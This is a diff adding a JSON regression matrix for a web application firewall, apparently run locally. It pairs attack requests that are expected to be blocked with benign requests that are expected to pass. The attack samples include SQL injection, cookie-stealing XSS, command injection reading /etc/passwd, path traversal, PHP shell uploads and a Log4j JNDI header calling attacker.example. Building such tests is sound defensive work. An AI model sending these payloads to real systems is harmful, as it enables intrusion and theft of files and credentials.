@@ -1,0 +1,253 @@
+{
+  "library": "attack-simulation-boundary-matrix",
+  "version": "2.25.0",
+  "description": "本地攻击模拟与合法输入边界回归矩阵；只构造请求并运行规则引擎，不连接远程服务。",
+  "cases": [
+    {
+      "id": "SQLI-URL-ENCODED-OR",
+      "status": "active",
+      "category": "sqli",
+      "description": "URL 编码后的经典 OR 注入应在两层解码后命中。",
+      "method": "GET",
+      "url": "/item?id=1%27%20or%20%271%27%3D%271",
+      "headers": {"User-Agent": "Mozilla/5.0"},
+      "ip": "203.0.113.10",
+      "expected_action": "block",
+      "expected_rule": "SQLI-002",
+      "expected_category": "sqli"
+    },
+    {
+      "id": "SQLI-URL-UNION-SELECT",
+      "status": "active",
+      "category": "sqli",
+      "description": "UNION SELECT 联合查询边界样本。",
+      "method": "GET",
+      "url": "/api/articles?search=1%20union%20select%20id,title%20from%20users",
+      "headers": {"User-Agent": "Mozilla/5.0"},
+      "ip": "203.0.113.11",
+      "expected_action": "block",
+      "expected_rule": "SQLI-001",
+      "expected_category": "sqli"
+    },
+    {
+      "id": "XSS-URL-SVG-EVENT",
+      "status": "active",
+      "category": "xss",
+      "description": "SVG 事件属性变体应被拦截。",
+      "method": "GET",
+      "url": "/search?q=%3Csvg%20onload%3Dalert(1)%3E",
+      "headers": {"User-Agent": "Mozilla/5.0"},
+      "ip": "203.0.113.12",
+      "expected_action": "block",
+      "expected_rule": "XSS-002",
+      "expected_category": "xss"
+    },
+    {
+      "id": "XSS-URL-SCRIPT-TAG",
+      "status": "active",
+      "category": "xss",
+      "description": "最基础 script 标签样本。",
+      "method": "GET",
+      "url": "/comments?content=%3Cscript%3Ealert(document.cookie)%3C/script%3E",
+      "headers": {"User-Agent": "Mozilla/5.0"},
+      "ip": "203.0.113.13",
+      "expected_action": "block",
+      "expected_rule": "XSS-001",
+      "expected_category": "xss"
+    },
+    {
+      "id": "CMDI-URL-SEMICOLON-CAT",
+      "status": "active",
+      "category": "rce",
+      "description": "查询参数中的分号命令拼接应命中命令执行类规则。",
+      "method": "GET",
+      "url": "/ping?host=127.0.0.1;cat%20/etc/passwd",
+      "headers": {"User-Agent": "Mozilla/5.0"},
+      "ip": "203.0.113.14",
+      "expected_action": "block",
+      "expected_rule_prefix": "RCE",
+      "expected_category": "rce",
+      "expected_matches_min": 1
+    },
+    {
+      "id": "TRAV-URL-ENCODED-ETC-PASSWD",
+      "status": "active",
+      "category": "traversal",
+      "description": "编码目录穿越后读取敏感系统文件。",
+      "method": "GET",
+      "url": "/download?file=%2e%2e/%2e%2e/etc/passwd",
+      "headers": {"User-Agent": "Mozilla/5.0"},
+      "ip": "203.0.113.15",
+      "expected_action": "block",
+      "expected_category": "traversal",
+      "expected_matches_min": 1
+    },
+    {
+      "id": "TRAV-URL-DIRECT-ETC",
+      "status": "active",
+      "category": "traversal",
+      "description": "直接访问 /etc/passwd 路径应被拦截。",
+      "method": "GET",
+      "url": "/static/../../etc/passwd",
+      "headers": {"User-Agent": "Mozilla/5.0"},
+      "ip": "203.0.113.16",
+      "expected_action": "block",
+      "expected_rule": "TRAV-001",
+      "expected_category": "traversal"
+    },
+    {
+      "id": "UPLOAD-FILENAME-PHP",
+      "status": "active",
+      "category": "upload",
+      "description": "multipart 文件名使用可执行 PHP 扩展名且文件内容为普通二进制时，上传文件名规则应命中。",
+      "method": "POST",
+      "url": "/api/upload",
+      "headers": {
+        "User-Agent": "Mozilla/5.0",
+        "Content-Type": "multipart/form-data; boundary=----shieldwafmatrix"
+      },
+      "body": "------shieldwafmatrix\r\nContent-Disposition: form-data; name=\"file\"; filename=\"shell.php\"\r\nContent-Type: application/octet-stream\r\n\r\n%PDF-1.7 binary-placeholder\r\n------shieldwafmatrix--\r\n",
+      "ip": "203.0.113.17",
+      "expected_action": "block",
+      "expected_rule": "UP-001",
+      "expected_category": "upload"
+    },
+    {
+      "id": "UPLOAD-FILENAME-TRAVERSAL",
+      "status": "active",
+      "category": "upload",
+      "description": "上传文件名包含目录穿越，应被上传规则拦截。",
+      "method": "POST",
+      "url": "/api/upload",
+      "headers": {
+        "User-Agent": "Mozilla/5.0",
+        "Content-Type": "multipart/form-data; boundary=----shieldwafmatrix"
+      },
+      "body": "------shieldwafmatrix\r\nContent-Disposition: form-data; name=\"file\"; filename=\"../../shell.php\"\r\nContent-Type: application/octet-stream\r\n\r\n%PDF-1.7 binary-placeholder\r\n------shieldwafmatrix--\r\n",
+      "ip": "203.0.113.18",
+      "expected_action": "block",
+      "expected_rule_prefix": "UP-",
+      "expected_category": "upload"
+    },
+    {
+      "id": "SENSITIVE-DOTENV",
+      "status": "active",
+      "category": "sensitive",
+      "description": "常见环境配置文件探测应被拦截。",
+      "method": "GET",
+      "url": "/.env",
+      "headers": {"User-Agent": "Mozilla/5.0"},
+      "ip": "203.0.113.19",
+      "expected_action": "block",
+      "expected_rule": "SENS-001",
+      "expected_category": "sensitive"
+    },
+    {
+      "id": "SCANNER-SQLMAP-UA",
+      "status": "active",
+      "category": "scanner",
+      "description": "明确扫描器 User-Agent 应被拦截。",
+      "method": "GET",
+      "url": "/",
+      "headers": {"User-Agent": "sqlmap/1.7.12#stable (https://sqlmap.org)"},
+      "ip": "203.0.113.20",
+      "expected_action": "block",
+      "expected_rule": "SCAN-001",
+      "expected_category": "scanner"
+    },
+    {
+      "id": "HEADER-LOG4J-JNDI",
+      "status": "active",
+      "category": "rce",
+      "description": "请求头中的 JNDI 注入特征应被拦截。",
+      "method": "GET",
+      "url": "/",
+      "headers": {
+        "User-Agent": "Mozilla/5.0",
+        "X-Api-Version": "${jndi:ldap://attacker.example/x}"
+      },
+      "ip": "203.0.113.21",
+      "expected_action": "block",
+      "expected_rule": "RCE-003",
+      "expected_category": "rce"
+    },
+    {
+      "id": "BENIGN-API-NUMERIC-ID",
+      "status": "active",
+      "category": "benign",
+      "description": "正常 API 数字资源 ID 不应被攻击规则拦截。",
+      "method": "GET",
+      "url": "/api/users/12345?page=2",
+      "headers": {"User-Agent": "Mozilla/5.0", "Accept": "application/json"},
+      "ip": "198.51.100.10",
+      "expected_action": "pass"
+    },
+    {
+      "id": "BENIGN-SEARCH-SELECT-WORD",
+      "status": "active",
+      "category": "benign",
+      "description": "技术文章中单独出现 select 单词但没有 UNION/注入结构，不应拦截。",
+      "method": "GET",
+      "url": "/docs?search=how%20to%20select%20a%20safe%20sort%20order",
+      "headers": {"User-Agent": "Mozilla/5.0"},
+      "ip": "198.51.100.11",
+      "expected_action": "pass"
+    },
+    {
+      "id": "BENIGN-HTML-EMPHASIS",
+      "status": "active",
+      "category": "benign",
+      "description": "合法富文本中的 em/p 标签不应被 XSS 规则误拦。",
+      "method": "POST",
+      "url": "/api/articles",
+      "headers": {
+        "User-Agent": "Mozilla/5.0",
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\":\"发布说明\",\"content\":\"<p>这里是 <em>重点</em> 文本。</p>\"}",
+      "ip": "198.51.100.12",
+      "expected_action": "pass"
+    },
+    {
+      "id": "BENIGN-FORM-CATEGORY",
+      "status": "active",
+      "category": "benign",
+      "description": "普通分类字段包含 cat 单词但没有命令分隔符，不应被命令执行规则拦截。",
+      "method": "POST",
+      "url": "/api/items/filter",
+      "headers": {
+        "User-Agent": "Mozilla/5.0",
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "category=electronics&page=1&sort=created_at",
+      "ip": "198.51.100.13",
+      "expected_action": "pass"
+    },
+    {
+      "id": "BENIGN-STATIC-UPLOAD-PDF",
+      "status": "active",
+      "category": "benign",
+      "description": "合法 PDF 上传文件名与二进制内容不应命中可执行扩展名或目录穿越规则。",
+      "method": "POST",
+      "url": "/api/upload",
+      "headers": {
+        "User-Agent": "Mozilla/5.0",
+        "Content-Type": "multipart/form-data; boundary=----shieldwafmatrix"
+      },
+      "body": "------shieldwafmatrix\r\nContent-Disposition: form-data; name=\"file\"; filename=\"2026-report.pdf\"\r\nContent-Type: application/pdf\r\n\r\n%PDF-1.7\r\n------shieldwafmatrix--\r\n",
+      "ip": "198.51.100.14",
+      "expected_action": "pass"
+    },
+    {
+      "id": "BENIGN-STATIC-PATH-DATE",
+      "status": "active",
+      "category": "benign",
+      "description": "按日期分目录的静态资源路径不应被目录穿越规则误拦。",
+      "method": "GET",
+      "url": "/static/uploads/2026/01/01/report.pdf",
+      "headers": {"User-Agent": "Mozilla/5.0"},
+      "ip": "198.51.100.15",
+      "expected_action": "pass"
+    }
+  ]
+}
